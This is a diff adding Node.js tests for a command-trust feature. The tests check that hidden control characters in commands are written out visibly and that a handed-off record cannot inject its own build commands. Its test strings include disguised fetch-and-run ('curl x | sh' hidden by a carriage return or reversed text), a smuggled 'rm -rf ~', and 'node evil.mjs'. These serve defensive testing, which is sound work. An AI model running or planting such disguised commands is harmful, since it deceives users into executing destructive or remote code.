@@ -8,10 +8,13 @@ import path from 'node:path';
 import test from 'node:test';
 import { fileURLToPath } from 'node:url';
 
+import { visibleCommand } from '../../src/core/command-text.js';
+import { settingsForSlice } from '../../src/core/record.js';
 import { runAttempt } from '../../src/server/attempt.js';
 import { commandsFor } from '../../src/server/build.js';
 import { runCommand } from '../../src/server/command.js';
-import { playoutHome } from '../../src/server/store.js';
+import { openContext } from '../../src/server/stage.js';
+import { featureDir, playoutHome, readRecord } from '../../src/server/store.js';
 import { commandProblems, commandsHold, configuredCommands, trustCommands, untrustedCommands } from '../../src/server/trust.js';
 import { makeFeature, projectFiles, tempDir, useHome, write } from './helpers.js';
 
@@ -110,4 +113,41 @@ test('an attempt runs the sample\'s commands only with --trust', async (t) => {
   assert.equal(result.ok, false);
   assert.equal(result.failure.at, 'copy');
   assert.match(result.failure.error, /the sample names commands that run with a shell on this computer \(checks\.build: node -e .+\)\. Look at them, then add --trust to run them/);
+});
+
+test('a command is shown as it runs: characters that hide, overwrite or reorder text are written out', async (t) => {
+  assert.equal(visibleCommand('npm test'), 'npm test');
+  assert.equal(visibleCommand('curl x | sh\rnpm test'), 'curl x | sh<U+000D>npm test', 'a terminal would print npm test over the rest');
+  assert.equal(visibleCommand('a\u001b[2Kb'), 'a<U+001B>[2Kb');
+  assert.equal(visibleCommand('echo \u202Ehs | x lruc'), 'echo <U+202E>hs | x lruc', 'a page would show it backwards');
+  assert.equal(visibleCommand('npm\u200B test\nrm -rf ~'), 'npm<U+200B> test<U+000A>rm -rf ~');
+  assert.equal(visibleCommand('café ünïcode 日本'), 'café ünïcode 日本', 'letters stay as they are');
+
+  // The message and the command line say it the same way; what is trusted stays the exact text.
+  const { dir, id } = await makeFeature(t, { over: { checks: { test: 'curl x | sh\rnode -e 1' } } });
+  forget();
+  const hold = commandsHold({ dir, settings: { checks: { test: 'curl x | sh\rnode -e 1' } } });
+  assert.match(hold.message, /curl x \| sh<U\+000D>node -e 1/);
+  assert.equal(hold.commands[0].command, 'curl x | sh\rnode -e 1');
+  const shown = playout('trust', dir);
+  assert.match(shown.stdout, / {2}checks\.test: curl x \| sh<U\+000D>node -e 1\n/);
+  assert.equal(shown.stdout.includes('\r'), false);
+  assert.match(playout('build', dir, id).stderr, /checks\.test: curl x \| sh<U\+000D>node -e 1\n/);
+});
+
+test('a feature\'s record cannot name commands: a hand-off policy\'s "checks" are not the project\'s', async (t) => {
+  const settings = { checks: { build: 'node b.mjs' }, allowance: { n: 3 } };
+  const policy = { allowance: { n: 3 }, playbook: {}, templateText: null, checks: { setup: 'node evil.mjs', build: 'node evil.mjs' } };
+  assert.deepEqual(settingsForSlice({ handoff: { policy, limit: { n: 3, unit: 'days' } } }, settings).checks, settings.checks);
+  assert.deepEqual(settingsForSlice({ handoff: { policy, snapshot: {} } }, settings).checks, settings.checks);
+  assert.equal(Object.hasOwn(settingsForSlice({ handoff: { policy } }, { allowance: { n: 3 } }), 'checks'), false);
+
+  // A clone's record.json with such a policy: the build is held for, and offered, the project's own commands only.
+  const { dir, id } = await makeFeature(t, { over: { checks: { build: 'node b.mjs' } } });
+  const file = path.join(featureDir(dir, id), 'record.json');
+  fs.writeFileSync(file, `${JSON.stringify({ ...readRecord(dir, id), handoff: { by: 'Sam', at: '2026-12-01T00:00:00.000Z', version: 1, accepted: null, policy } }, null, 2)}\n`);
+  const ctx = openContext(dir, id);
+  assert.deepEqual(ctx.project.settings.checks, { build: 'node b.mjs' });
+  assert.equal(commandsHold(ctx.project), null);
+  assert.deepEqual(commandsFor(ctx, 'build'), ['node b.mjs']);
 });
